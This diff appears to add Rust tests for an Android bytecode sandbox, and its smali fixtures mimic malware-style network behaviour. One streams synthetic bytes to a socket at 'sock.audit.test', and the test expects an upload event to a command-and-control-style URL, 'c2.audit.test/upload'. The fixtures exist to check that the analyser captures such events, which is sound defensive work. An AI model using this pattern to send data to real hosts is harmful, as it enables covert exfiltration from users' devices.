+    invoke-virtual {v0}, Ljava/net/HttpURLConnection;->disconnect()V
+
+    # Connected socket: write 4096 bytes 1 by 1
+    new-instance v0, Ljava/net/Socket;
+    const-string v1, "sock.audit.test"
+    const/16 v2, 0x1f90
+    invoke-direct {v0, v1, v2}, Ljava/net/Socket;-><init>(Ljava/lang/String;I)V
+    invoke-virtual {v0}, Ljava/net/Socket;->getOutputStream()Ljava/io/OutputStream;
+    move-result-object v7
+    const/4 v3, 0x0
+    const/16 v4, 0x1000
+    :sock_write_loop
+    if-ge v3, v4, :sock_write_done
+    xor-int/lit8 v8, v3, 0x5a
+    and-int/lit16 v8, v8, 0xff
+    invoke-virtual {v7, v8}, Ljava/io/OutputStream;->write(I)V
+    add-int/lit8 v3, v3, 0x1
+    goto :sock_write_loop
+    :sock_write_done
+    invoke-virtual {v7}, Ljava/io/OutputStream;->flush()V
+    invoke-virtual {v0}, Ljava/net/Socket;->close()V
+
+    return v6
+.end method
+
+# Unconnected Socket: write before connect(InetSocketAddress) must NOT record ":0"!
+.method public static writeBeforeSocketConnect()V
+    .registers 4
+    new-instance v0, Ljava/net/Socket;
+    invoke-direct {v0}, Ljava/net/Socket;-><init>()V
+    invoke-virtual {v0}, Ljava/net/Socket;->getOutputStream()Ljava/io/OutputStream;
+    move-result-object v1
+    const-string v2, "PRE"
+    invoke-virtual {v2}, Ljava/lang/String;->getBytes()[B
+    move-result-object v2
+    invoke-virtual {v1, v2}, Ljava/io/OutputStream;->write([B)V
+    invoke-virtual {v1}, Ljava/io/OutputStream;->flush()V
+
+    new-instance v2, Ljava/net/InetSocketAddress;
+    const-string v3, "late.audit.test"
+    const/16 v1, 0x2328
+    invoke-direct {v2, v3, v1}, Ljava/net/InetSocketAddress;-><init>(Ljava/lang/String;I)V
+    invoke-virtual {v0, v2}, Ljava/net/Socket;->connect(Ljava/net/SocketAddress;)V
+
+    invoke-virtual {v0}, Ljava/net/Socket;->getOutputStream()Ljava/io/OutputStream;
+    move-result-object v1
+    const-string v2, "-POST"
+    invoke-virtual {v2}, Ljava/lang/String;->getBytes()[B
+    move-result-object v2
+    invoke-virtual {v1, v2}, Ljava/io/OutputStream;->write([B)V
+    invoke-virtual {v0}, Ljava/net/Socket;->close()V
+    return-void
+.end method
+"#;
+
+#[test]
+fn w15_audit_http_header_caps_and_incremental_stream_writes() {
+    with_smali(&[("W15AuditNet.smali", W15_AUDIT_HTTP_SOCKET_SMALI)], |p| {
+        let lift = lift_fn(p);
+        let mid = find_method(
+            p,
+            "Ltest/W15AuditNet;",
+            "exerciseHeadersAndByteWrites",
+            "()I",
+        );
+        let mut req = base_req(mid, vec![]);
+        req.max_fuel = 5_000_000;
+        let rep = eval_sandbox_report(p, &lift, None, None, SandboxRequest::new(req));
+        assert_eq!(rep.response.status, EvalStatus::Returned, "{rep:?}");
+
+        // X-Pad value must be strictly bounded by MAX_HTTP_HEADER_VALUE_BYTES (4 KiB).
+        let Some(WireValue::Int(xpad_len)) = rep.response.value else {
+            panic!("expected Int return, got {:?}", rep.response.value);
+        };
+        assert!(
+            xpad_len > 0 && xpad_len <= 4096,
+            "X-Pad length must be capped at 4096, got {xpad_len}"
+        );
+
+        assert_eq!(rep.events.len(), 2, "expected 2 events: {:?}", rep.events);
+
+        // 1. HttpRequest event: bounded detail (<= 8 KiB) + exact 4 KiB incrementally written body.
+        let http_ev = &rep.events[0];
+        assert_eq!(http_ev.kind, EvalEventKind::HttpRequest);
+        assert_eq!(&*http_ev.target, "https://c2.audit.test/upload");
+        assert!(
+            http_ev.detail.len() <= 8 * 1024,
+            "event detail must be capped at 8 KiB, got {}",
+            http_ev.detail.len()
+        );
+        let http_body = http_ev.body.as_deref().expect("http body");
+        assert_eq!(http_body.len(), 4096);
+        let expected_http: Vec<u8> = (0..4096usize).map(|i| (i & 0xff) as u8).collect();
+        assert_eq!(http_body, expected_http.as_slice());
+
+        // 2. SocketConnect event: exact 4 KiB incrementally written body.
+        let sock_ev = &rep.events[1];
+        assert_eq!(sock_ev.kind, EvalEventKind::SocketConnect);
+        assert_eq!(&*sock_ev.target, "sock.audit.test:8080");
+        let sock_body = sock_ev.body.as_deref().expect("socket body");
+        assert_eq!(sock_body.len(), 4096);
+        let expected_sock: Vec<u8> = (0..4096usize).map(|i| ((i ^ 0x5a) & 0xff) as u8).collect();
+        assert_eq!(sock_body, expected_sock.as_slice());
+
+        // 3. Socket write before connect(InetSocketAddress) records real host:port (never ":0")!
+        let m_late = find_method(p, "Ltest/W15AuditNet;", "writeBeforeSocketConnect", "()V");
+        let rep_late = eval_sandbox_report(
+            p,
+            &lift,
+            None,
+            None,
+            SandboxRequest::new(base_req(m_late, vec![])),
+        );
+        assert_eq!(rep_late.response.status, EvalStatus::Void, "{rep_late:?}");
+        assert_eq!(rep_late.events.len(), 1, "{:?}", rep_late.events);
+        assert_eq!(rep_late.events[0].kind, EvalEventKind::SocketConnect);
+        assert_eq!(&*rep_late.events[0].target, "late.audit.test:9000");
+        assert_eq!(rep_late.events[0].body.as_deref(), Some(&b"PRE-POST"[..]));
+    })
+    .expect("smali test ran");
+}
+
+const W15_AUDIT_POLICY_RESET_SMALI: &str = r#".class public Ltest/W15PolicyReset;
+.super Ljava/lang/Object;
+
+.method public static helper(Ljava/lang/String;)Ljava/lang/String;
+    .registers 1
+    return-object p0
+.end method
+
+.method public static fetchAndTap()Ljava/lang/String;
+    .registers 6
+    const-string v0, "tap-payload"
+    invoke-static {v0}, Ltest/W15PolicyReset;->helper(Ljava/lang/String;)Ljava/lang/String;
+    move-result-object v0
+
+    new-instance v1, Ljava/net/URL;
+    const-string v2, "https://api.reset.test/v1"
+    invoke-direct {v1, v2}, Ljava/net/URL;-><init>(Ljava/lang/String;)V
+    invoke-virtual {v1}, Ljava/net/URL;->openConnection()Ljava/net/URLConnection;
+    move-result-object v1
+    check-cast v1, Ljava/net/HttpURLConnection;
+    invoke-virtual {v1}, Ljava/net/HttpURLConnection;->getResponseCode()I
+    move-result v2
+    invoke-virtual {v1}, Ljava/net/HttpURLConnection;->getInputStream()Ljava/io/InputStream;
+    move-result-object v1
+    const/16 v3, 0x20
+    new-array v3, v3, [B
+    invoke-virtual {v1, v3}, Ljava/io/InputStream;->read([B)I
+    move-result v4
+    new-instance v5, Ljava/lang/StringBuilder;
+    invoke-direct {v5}, Ljava/lang/StringBuilder;-><init>()V
+    invoke-virtual {v5, v2}, Ljava/lang/StringBuilder;->append(I)Ljava/lang/StringBuilder;
+    const-string v1, ":"
+    invoke-virtual {v5, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    if-lez v4, :empty
+    new-instance v1, Ljava/lang/String;
+    const/4 v2, 0x0
+    invoke-direct {v1, v3, v2, v4}, Ljava/lang/String;-><init>([BII)V
+    invoke-virtual {v5, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    :empty
+    invoke-virtual {v5}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    move-result-object v0
+    return-object v0
+.end method
+"#;
+
+#[test]
+fn w15_audit_session_update_call_policy_clears_capture_calls_and_http_mocks() {
+    with_smali(
+        &[("W15PolicyReset.smali", W15_AUDIT_POLICY_RESET_SMALI)],
+        |p| {
+            let lift = lift_fn(p);
+            let mid = find_method(
+                p,
+                "Ltest/W15PolicyReset;",
+                "fetchAndTap",
+                "()Ljava/lang/String;",
+            );
+            let mut sess = SandboxSession::new(p, &lift, None, None, SandboxPolicy::default());
+
+            // Call #1: set capture_calls + http_mocks.
+            sess.update_call_policy(
+                TraceConfig::default(),
+                vec!["W15PolicyReset.helper".to_owned()],
+                vec![EvalHttpMock {
+                    url_prefix: "https://api.reset.test/v1".into(),
+                    status: 201,
+                    body: b"MOCKED".to_vec(),
+                }],
+            );
+            let rep1 = sess.call(&base_req(mid, vec![]));
+            assert_eq!(rep1.response.status, EvalStatus::Returned, "{rep1:?}");
+            assert_eq!(
+                wire_text(rep1.response.value.as_ref().unwrap()),
+                "201:MOCKED"
+            );
+            assert!(
+                rep1.events
+                    .iter()
+                    .any(|e| e.kind == EvalEventKind::CallCapture),
+                "call #1 should record CallCapture: {:?}",
+                rep1.events
+            );
+
+            // Call #2: pass EMPTY capture_calls and EMPTY http_mocks — must unconditionally clear!
+            sess.update_call_policy(TraceConfig::default(), Vec::new(), Vec::new());
+            assert!(sess.policy().capture_calls.is_empty());
+            assert!(sess.policy().http_mocks.is_empty());
+
+            let rep2 = sess.call(&base_req(mid, vec![]));
+            assert_eq!(rep2.response.status, EvalStatus::Returned, "{rep2:?}");
+            assert_eq!(wire_text(rep2.response.value.as_ref().unwrap()), "200:");
+            assert!(
+                rep2.events
+                    .iter()
+                    .all(|e| e.kind != EvalEventKind::CallCapture),
+                "call #2 must NOT record CallCapture after reset: {:?}",
+                rep2.events
+            );
+        },
+    )
+    .expect("smali test ran");
+}
+
+const W15_AUDIT_SAVED_APP_SMALI: &str = r#".class public Ltest/W15SavedApp;
+.super Landroid/app/Application;
+
+.field private token:Ljava/lang/String;
+.field private attachedCtx:Landroid/content/Context;
+
+.method public constructor <init>()V
+    .registers 2
+    invoke-direct {p0}, Landroid/app/Application;-><init>()V
+    const-string v0, "init"
+    iput-object v0, p0, Ltest/W15SavedApp;->token:Ljava/lang/String;
+    return-void
+.end method
+
+.method protected attachBaseContext(Landroid/content/Context;)V
+    .registers 3
+    iput-object p1, p0, Ltest/W15SavedApp;->attachedCtx:Landroid/content/Context;
+    const-string v0, "attached-secret"
+    iput-object v0, p0, Ltest/W15SavedApp;->token:Ljava/lang/String;
+    return-void
+.end method
+
+.method public onCreate()Ljava/lang/String;
+    .registers 4
+    new-instance v0, Ljava/lang/StringBuilder;
+    invoke-direct {v0}, Ljava/lang/StringBuilder;-><init>()V
+    iget-object v1, p0, Ltest/W15SavedApp;->token:Ljava/lang/String;
+    invoke-virtual {v0, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    const-string v1, "|"
+    invoke-virtual {v0, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    iget-object v1, p0, Ltest/W15SavedApp;->attachedCtx:Landroid/content/Context;
+    if-ne v1, p0, :diff
+    const-string v2, "same-instance"
+    goto :emit
+    :diff
+    const-string v2, "different-instance"
+    :emit
+    invoke-virtual {v0, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    invoke-virtual {v0}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    move-result-object v0
+    return-object v0
+.end method
+"#;
+
+#[test]
+fn w15_audit_save_new_and_reuse_persists_instance_fields_across_session_calls() {
+    with_smali(&[("W15SavedApp.smali", W15_AUDIT_SAVED_APP_SMALI)], |p| {
+        let lift = lift_fn(p);
+        let m_attach = find_method(
+            p,
+            "Ltest/W15SavedApp;",
+            "attachBaseContext",
+            "(Landroid/content/Context;)V",
+        );
+        let m_create = find_method(p, "Ltest/W15SavedApp;", "onCreate", "()Ljava/lang/String;");
+        let mut sess = SandboxSession::new(p, &lift, None, None, SandboxPolicy::default());
+
+        // Missing reuse key must refuse cleanly before save_new runs.
+        let req_missing = base_req(
+            m_create,
+            vec![WireValue::Unknown {
+                ty: "Ltest/W15SavedApp;".into(),
+                receiver: true,
+            }],
+        );
+        let rep_missing =
+            sess.call_with_constructed_args(&req_missing, &[(0, "reuse:app".to_owned())]);
+        assert_eq!(rep_missing.response.status, EvalStatus::Refused);
+
+        // Call #1: attachBaseContext with save_new:app:<AppClass> + same_arg:0
+        let req_attach = base_req(
+            m_attach,
+            vec![
+                WireValue::Unknown {
+                    ty: "Ltest/W15SavedApp;".into(),
+                    receiver: true,
+                },
+                WireValue::Unknown {
+                    ty: "Landroid/content/Context;".into(),
+                    receiver: false,
+                },
+            ],
+        );
+        let rep_attach = sess.call_with_constructed_args(
+            &req_attach,
+            &[
+                (0, "save_new:app:Ltest/W15SavedApp;".to_owned()),
+                (1, "same_arg:0".to_owned()),
+            ],
+        );
+        assert_eq!(
+            rep_attach.response.status,
+            EvalStatus::Void,
+            "{rep_attach:?}"
+        );
+
+        // Call #2: onCreate with reuse:app sees the exact same receiver and mutated fields!
+        let req_create = base_req(
+            m_create,
+            vec![WireValue::Unknown {
+                ty: "Ltest/W15SavedApp;".into(),
+                receiver: true,
+            }],
+        );
+        let rep_create =
+            sess.call_with_constructed_args(&req_create, &[(0, "reuse:app".to_owned())]);
+        assert_eq!(
+            rep_create.response.status,
+            EvalStatus::Returned,
+            "{rep_create:?}"
+        );
+        assert_eq!(
+            wire_text(rep_create.response.value.as_ref().unwrap()),
+            "attached-secret|same-instance"
+        );
+    })
+    .expect("smali test ran");
+}
+
+const W15_AUDIT_LINKEDLIST_FUEL_SMALI: &str = r".class public Ltest/W15LinkedListFuel;
+.super Ljava/lang/Object;
+
+.method public static frontOps(I)I
+    .registers 5
+    new-instance v0, Ljava/util/LinkedList;
+    invoke-direct {v0}, Ljava/util/LinkedList;-><init>()V
+    const/4 v1, 0x0
+    :push_loop
+    if-ge v1, p0, :pop_init
+    invoke-static {v1}, Ljava/lang/Integer;->valueOf(I)Ljava/lang/Integer;
+    move-result-object v2
+    invoke-virtual {v0, v2}, Ljava/util/LinkedList;->addFirst(Ljava/lang/Object;)V
+    add-int/lit8 v1, v1, 0x1
+    goto :push_loop
+    :pop_init
+    const/4 v3, 0x0
+    :pop_loop
+    invoke-virtual {v0}, Ljava/util/LinkedList;->isEmpty()Z
+    move-result v1
+    if-nez v1, :done
+    invoke-virtual {v0}, Ljava/util/LinkedList;->removeFirst()Ljava/lang/Object;
+    add-int/lit8 v3, v3, 0x1
+    goto :pop_loop
+    :done
+    return v3
+.end method
+";
+
+#[test]
+fn w15_audit_linked_list_front_ops_charge_shift_fuel() {
+    with_smali(
+        &[("W15LinkedListFuel.smali", W15_AUDIT_LINKEDLIST_FUEL_SMALI)],
+        |p| {
+            let lift = lift_fn(p);
+            let mid = find_method(p, "Ltest/W15LinkedListFuel;", "frontOps", "(I)I");
+            let mut req = base_req(mid, vec![WireValue::Int(200)]);
+            req.max_fuel = 500_000;
+            let rep = eval_sandbox(p, &lift, None, None, &req);
+            assert_eq!(rep.status, EvalStatus::Returned, "{rep:?}");
+            assert_eq!(rep.value, Some(WireValue::Int(200)));
+            // 200 addFirst + 200 removeFirst shift 2 * (0 + 1 + ... + 199) = 39,800 elements.
+            assert!(
+                rep.fuel_used >= 39_800,
+                "LinkedList front ops must charge O(N) shift fuel, used only {}",
+                rep.fuel_used
+            );
+        },
+    )
     .expect("smali test ran");
 }
